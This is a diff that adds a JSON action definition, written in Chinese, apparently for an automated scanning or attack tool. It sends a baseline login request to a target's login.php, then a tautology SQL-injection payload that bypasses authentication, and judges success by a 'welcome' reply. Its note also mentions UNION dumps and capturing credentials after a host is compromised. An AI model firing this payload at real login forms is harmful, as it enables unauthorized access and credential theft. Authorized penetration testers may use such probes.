@@ -1,0 +1,36 @@
+{
+  "schema_version": 1,
+  "action_id": "sqli-detect-form",
+  "title": "漏扫发现：HTTP 表单注入探测（基线对照 + expect 机械判定）",
+  "category": "recon",
+  "risk": "high",
+  "note": "两步对照探测：先发无害基线请求确认端点行为（expect 失败 marker），再发恒真注入载荷，expect 命中成功 marker 即机械判定注入有效。无回显型注入点（查询结果不回显）不适用 UNION 拖库——凭据缴获走落马后文件面。载荷 URL 编码形态内嵌；url 按现场改。",
+  "steps": [
+    {
+      "step_id": "baseline",
+      "title": "基线请求（确认端点失败 marker 在场）",
+      "kind": "request",
+      "args": {
+        "url": "http://{target_host}/login.php",
+        "method": "POST",
+        "headers": "Content-Type: application/x-www-form-urlencoded",
+        "body": "user=probe_baseline_nosuch&pass=probe_baseline_nosuch"
+      },
+      "expect": {"output_contains": ["login failed"]},
+      "on_fail": "continue"
+    },
+    {
+      "step_id": "inject",
+      "title": "恒真注入探测（命中 welcome 即判定注入有效）",
+      "kind": "request",
+      "args": {
+        "url": "http://{target_host}/login.php",
+        "method": "POST",
+        "headers": "Content-Type: application/x-www-form-urlencoded",
+        "body": "user=admin%27+or+%271%27%3D%271%27+--+gc&pass=x"
+      },
+      "expect": {"output_contains": ["welcome"]},
+      "on_fail": "continue"
+    }
+  ]
+}
